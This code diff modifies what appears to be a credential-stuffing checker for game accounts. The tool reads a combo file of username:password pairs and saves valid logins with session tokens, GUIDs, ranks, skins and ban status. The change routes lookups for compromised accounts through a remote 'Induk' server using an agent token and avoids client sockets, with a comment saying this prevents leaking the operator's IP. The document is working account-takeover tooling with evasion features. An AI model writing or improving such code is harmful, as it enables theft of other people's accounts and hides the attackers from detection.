@@ -1241,9 +1241,47 @@ def _extract_ban_reason(info_res) -> str | None:
     return None
 
 
+def _induk_lookup_cfg() -> tuple[str, str]:
+    """Return (induk_url, agent_token) when running under Induk so valid lookups stay server-side."""
+    url = (os.environ.get('INDUK_URL') or '').strip().rstrip('/')
+    tok = (os.environ.get('AGENT_TOKEN') or '').strip()
+    if url.startswith(('http://', 'https://')) and tok:
+        return url, tok
+    return '', ''
+
+
 async def _lookup_valid_info_async(dm, guid_int: int, sess: str, upas: str = "", wid: int = 0):
     global _lookup_exec
-    if not (INFO_OK and guid_int and sess and dm):
+    induk_url, ag_tok = _induk_lookup_cfg()
+    if not guid_int or not sess:
+        return None
+    if induk_url:
+        _tlk = time.monotonic()
+        try:
+            sc, rdata = await asyncio.wait_for(
+                _gw_api_call(
+                    induk_url, ag_tok, 'POST', '/api/v1/agent/lookup-valid',
+                    {'guid': guid_int, 'session': sess, 'upas': upas}, timeout_s=34.0,
+                ),
+                timeout=36.0,
+            )
+            _PERF.record_stall('lookup', time.monotonic() - _tlk)
+            if sc == 200 and isinstance(rdata, dict) and isinstance(rdata.get('info_res'), dict):
+                return rdata['info_res']
+            if sc != 200:
+                _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Server info HTTP {sc} GUID {guid_int}{W}")
+                dbg(f"w{wid} server lookup HTTP {sc} ({guid_int}): {rdata}")
+        except asyncio.CancelledError:
+            raise
+        except Exception as ie:
+            _PERF.record_stall('lookup', time.monotonic() - _tlk)
+            _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Server info timeout/err GUID {guid_int}: {type(ie).__name__}{W}")
+            dbg(f"w{wid} server lookup err ({guid_int}): {ie}")
+        # Never fall back to client TCP socket when Induk server lookup is active (prevents host IP leak)
+        _LIVE_LOGS.append(f" {c(GOLD)}!{W}  {c(GOLD)}Full info failed/empty for GUID {guid_int} ({upas.split(':',1)[0]}){W}")
+        return None
+
+    if not (INFO_OK and dm):
         return None
     _res_info = None
     loop = asyncio.get_running_loop()
@@ -1302,7 +1340,7 @@ async def handle_result(kind: str, res_data: dict, user: str, passw: str, dec_d:
         gi_i = info_res.get('data', {}).get('game_info', {}) if info_res and info_res.get('status') == 'success' else {}
         gid_s = f"{bi_i.get('player_id')}({bi_i.get('server')})" if bi_i.get('player_id') and bi_i.get('player_id') != 'Unknown' else ''
         extra_tag = f"|ID:{gid_s}|Skin:{bi_i.get('skin_count', 0)}|Rank:{gi_i.get('current_rank', 'Unknown')}" if gid_s else (
-            "|WARN:BanUnchecked" if (INFO_OK and guid and sess and info_res is None) else ""
+            "|WARN:BanUnchecked" if ((INFO_OK or bool(_induk_lookup_cfg()[0])) and guid and sess and info_res is None) else ""
         )
         append_line(FILES['VALID'], f"{user}:{passw}|{sess}|{guid}|{name}|{iso_time}{extra_tag}")
         full_card = info_res.get('full_card') if isinstance(info_res, dict) else None
@@ -6721,9 +6759,11 @@ async def async_main():
         p_out(f"{c(GREEN)}[*] All accounts in the combo file have already been checked.{W}")
         return
 
-    # Initialize DeviceManager
+    # Initialize DeviceManager (skip client-side devices/sockets when Induk server handles valid lookups)
     dm = None
-    if INFO_OK and DeviceManager:
+    if _induk_lookup_cfg()[0]:
+        p_out(f"{c(GREEN)}[*] Player Info Lookup : SERVER (Induk){W}")
+    elif INFO_OK and DeviceManager:
         try:
             dev_file = DEVICES_FILE if os.path.exists(DEVICES_FILE) else os.path.join(PROJECT_ROOT, 'Base', 'devices.txt')
             dm = DeviceManager(dev_file)
@@ -7159,7 +7199,7 @@ async def async_main():
                     except RuntimeError:
                         pass
         _hb_task = asyncio.create_task(_tui_heartbeat())
-        _lookup_workers_n = min(24, max(8, NUM_CONTEXTS * 2)) if (INFO_OK and dm) else 4
+        _lookup_workers_n = min(24, max(8, NUM_CONTEXTS * 2)) if ((INFO_OK and dm) or _induk_lookup_cfg()[0]) else 4
         lookup_tasks = [
             asyncio.create_task(_valid_lookup_worker(valid_lookup_q, dm, wid=li))
             for li in range(_lookup_workers_n)
